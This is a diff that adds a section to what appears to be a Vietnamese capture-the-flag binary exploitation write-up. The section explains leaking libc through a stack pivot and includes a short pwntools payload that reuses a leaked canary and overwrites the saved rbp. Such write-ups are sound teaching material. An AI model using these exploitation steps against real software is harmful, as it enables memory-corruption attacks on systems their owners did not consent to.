@@ -1252,3 +1252,32 @@ Nối chuỗi đến rồi leak được stack:
 <img width="732" height="182" alt="image" src="https://github.com/user-attachments/assets/f48914d7-996c-4f27-b6e7-624c0aa74597" />
 
 # 3. Leak Libc
+
+Trong vùng stack hiện tại không có địa chỉ libc để leak. Để tiếp tục khai thì cần đổi vùng stack sang chỗ khác.
+
+### 3.1 Stack pivot
+
+Phần khoanh vùng này là stack frame của main:
+
+<img width="942" height="437" alt="image" src="https://github.com/user-attachments/assets/e87ccc7e-b2e8-42a7-8d72-fc716c9aaf95" />
+
+Trong đó có địa chỉ libc để leak.
+
+Chọn nơi để stack pivot:
+
+<img width="936" height="422" alt="image" src="https://github.com/user-attachments/assets/7162c8eb-91ea-4b1e-96f8-d3cc674de613" />
+
+Chọn địa chỉ này vì nằm ngay dưới là địa chỉ main để làm saved rip. Lúc đó ta mới ghi đè byte cuối để return tiếp được.
+
+### - Script: 
+```py
+payload=b'\x00'*0x18
+payload+=p64(canary)
+payload+=p64(stack_leak+0x28)	#stack pivot
+payload+=b'\x19'	
+p.sendafter(b'>',payload)
+```
+
+Lúc này đã ghi đè được saved rbp của gift bằng địa chỉ mà ta muốn stack pivot đến:
+
+<img width="955" height="462" alt="image" src="https://github.com/user-attachments/assets/2c145b80-6056-46f0-b9d4-00917e344038" />
